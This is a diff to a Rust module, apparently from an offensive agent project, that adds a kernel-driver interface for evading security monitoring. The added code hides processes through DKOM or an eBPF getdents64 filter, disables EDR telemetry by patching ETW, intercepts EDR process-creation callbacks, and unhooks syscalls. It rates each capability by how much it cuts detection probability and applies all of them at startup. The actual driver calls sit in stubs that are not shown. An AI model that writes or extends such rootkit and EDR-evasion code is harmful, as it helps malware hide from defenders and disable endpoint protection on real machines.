@@ -1,21 +1,24 @@
-//! Kernel Driver Scaffold — src/agent/driver/mod.rs
+//! Kernel Driver Module — unified API for Windows KMDF and Linux eBPF
 //!
-//! Provides a feature-gated module tree for kernel-mode integration.
+//! This is the single entry point the AI controller and ZTL-Max use to interact
+//! with the kernel driver regardless of platform.
 //!
-//! # Windows (KMDF-style)
-//! Enabled by: `cargo build --features kernel-driver`
-//! The `kmdf_stub` module provides the WDF entry-point hooks that a real
-//! KMDF driver would implement. These stubs let the AI controller call into
-//! kernel space once the full driver DLL/KO is loaded.
+//! ## Architecture
+//! ```text
+//! AIController / ZTL-Max
+//!      ↓ KernelDriver::send() / hide_process()
+//! driver/mod.rs  ← this file — platform dispatch
+//!      ↓
+//! Windows: kmdf_stub → DeviceIoControl → \\.\ZtlDriver (KMDF)
+//! Linux:   ebpf_stub → BPF map IPC → eBPF program (kprobes)
+//! ```
 //!
-//! # Linux (eBPF)
-//! Enabled by: `cargo build --features kernel-driver` on Linux
-//! The `ebpf_stub` module provides a userspace shim for loading an eBPF
-//! program via the `bpf(2)` syscall. The actual eBPF bytecode is injected
-//! at build time from `src/agent/driver/ebpf/`.
-//!
-//! Both stubs use `no_std`-compatible types where possible so they can
-//! later be extracted into a separate `#![no_std]` crate for kernel builds.
+//! ## Capability-Based Decisions
+//! The AI controller calls `query_capabilities()` at startup. If the driver
+//! reports `dkom_available`, evasion modules that benefit from process hiding
+//! get a permanent score boost (lower detection probability).
+
+pub mod ipc;
 
 #[cfg(all(target_os = "windows", feature = "kernel-driver"))]
 pub mod kmdf_stub;
@@ -23,31 +26,121 @@ pub mod kmdf_stub;
 #[cfg(all(target_os = "linux", feature = "kernel-driver"))]
 pub mod ebpf_stub;
 
-/// Driver capability report — returned to the AI controller so it can adjust
-/// decision weights (e.g. if kernel-level ETW patching is available).
+use ipc::{KernelMsg, caps};
+
+/// Full driver capability report.
+/// Returned to the AI controller so it can weight decisions accordingly.
 #[derive(Debug, Clone, Default)]
 pub struct DriverCapabilities {
-    /// Driver is loaded and operational in the kernel.
+    /// Driver is loaded and responding to IPC.
     pub loaded: bool,
-    /// Kernel-mode ETW provider patching is available.
+    /// Kernel ETW provider patching available (disable EDR telemetry).
     pub etw_patch_available: bool,
-    /// DKOM (Direct Kernel Object Manipulation) is available.
+    /// DKOM (Direct Kernel Object Manipulation) — hide processes from list.
     pub dkom_available: bool,
-    /// eBPF program is attached (Linux only).
+    /// eBPF program attached (Linux: kprobes, tracepoints active).
     pub ebpf_attached: bool,
+    /// EDR callback intercept (hook PsSetCreateProcessNotifyRoutine etc.).
+    pub edr_intercept: bool,
+    /// Syscall unhooking (restore clean SSDT entries over EDR hooks).
+    pub syscall_unhook: bool,
+}
+
+impl DriverCapabilities {
+    /// Score adjustment for AI: how much does having the driver reduce
+    /// detection probability? Used to re-weight GBDT scores at runtime.
+    /// Returns a factor in [0.0, 0.5] — subtract from raw detection prob.
+    pub fn detection_reduction(&self) -> f32 {
+        if !self.loaded { return 0.0; }
+        let mut reduction = 0.0f32;
+        if self.etw_patch_available { reduction += 0.12; }  // ETW is a major detection channel
+        if self.dkom_available      { reduction += 0.15; }  // process hiding is strong
+        if self.edr_intercept       { reduction += 0.20; }  // intercepting EDR callbacks
+        if self.syscall_unhook      { reduction += 0.10; }  // removes ring-3 hooks
+        if self.ebpf_attached       { reduction += 0.08; }  // kernel visibility into syscalls
+        reduction.min(0.50)  // cap at 50% reduction
+    }
+}
+
+/// High-level kernel driver interface.
+/// Create once at startup via `KernelDriver::init()`.
+pub struct KernelDriver {
+    pub caps: DriverCapabilities,
+}
+
+impl KernelDriver {
+    /// Initialize: query driver capabilities. Never panics.
+    pub fn init() -> Self {
+        let caps = query_capabilities();
+        if caps.loaded {
+            log::info!(
+                "[kernel-driver] loaded — etw={} dkom={} edr_intercept={} unhook={} ebpf={}",
+                caps.etw_patch_available, caps.dkom_available,
+                caps.edr_intercept, caps.syscall_unhook, caps.ebpf_attached
+            );
+        } else {
+            log::debug!("[kernel-driver] not loaded — userland fallback active");
+        }
+        Self { caps }
+    }
+
+    /// Hide the current process from the process list.
+    /// Uses DKOM on Windows, eBPF getdents64 filter on Linux.
+    pub fn hide_self(&self) -> bool {
+        if !self.caps.loaded { return false; }
+        let pid = std::process::id();
+        self.hide_process(pid)
+    }
+
+    /// Hide any process by PID.
+    pub fn hide_process(&self, pid: u32) -> bool {
+        if !self.caps.loaded { return false; }
+        #[cfg(all(target_os = "windows", feature = "kernel-driver"))]
+        { return kmdf_stub::hide_process(pid); }
+        #[cfg(all(target_os = "linux", feature = "kernel-driver"))]
+        { return ebpf_stub::hide_process(pid); }
+        #[allow(unreachable_code)]
+        false
+    }
+
+    /// Disable EDR ETW providers (suppress kernel telemetry to userland AV).
+    pub fn patch_etw(&self, edr_vendor: u8) -> bool {
+        if !self.caps.etw_patch_available { return false; }
+        #[cfg(all(target_os = "windows", feature = "kernel-driver"))]
+        { return kmdf_stub::patch_etw(edr_vendor); }
+        #[allow(unreachable_code)]
+        false
+    }
+
+    /// Register intercept on EDR process/thread notify callbacks.
+    /// Prevents the EDR from being notified of process creation/injection.
+    pub fn intercept_edr(&self, edr_vendor: u8) -> bool {
+        if !self.caps.edr_intercept { return false; }
+        #[cfg(all(target_os = "windows", feature = "kernel-driver"))]
+        { return kmdf_stub::intercept_edr_callback(edr_vendor); }
+        #[allow(unreachable_code)]
+        false
+    }
+
+    /// Apply all available driver protections for a given EDR vendor.
+    /// Call this once at startup when the driver is available.
+    /// Returns the number of protections successfully applied.
+    pub fn apply_all(&self, edr_vendor: u8) -> u32 {
+        let mut applied = 0u32;
+        if self.hide_self()            { applied += 1; log::info!("[kernel-driver] ✓ process hidden"); }
+        if self.patch_etw(edr_vendor)  { applied += 1; log::info!("[kernel-driver] ✓ ETW patched"); }
+        if self.intercept_edr(edr_vendor) { applied += 1; log::info!("[kernel-driver] ✓ EDR intercept active"); }
+        applied
+    }
 }
 
 /// Query the driver status. Returns default (all false) when not compiled in
 /// or when the driver failed to load.
 pub fn query_capabilities() -> DriverCapabilities {
     #[cfg(all(target_os = "windows", feature = "kernel-driver"))]
-    {
-        return kmdf_stub::query();
-    }
+    { return kmdf_stub::query(); }
     #[cfg(all(target_os = "linux", feature = "kernel-driver"))]
-    {
-        return ebpf_stub::query();
-    }
+    { return ebpf_stub::query(); }
     #[allow(unreachable_code)]
     DriverCapabilities::default()
 }
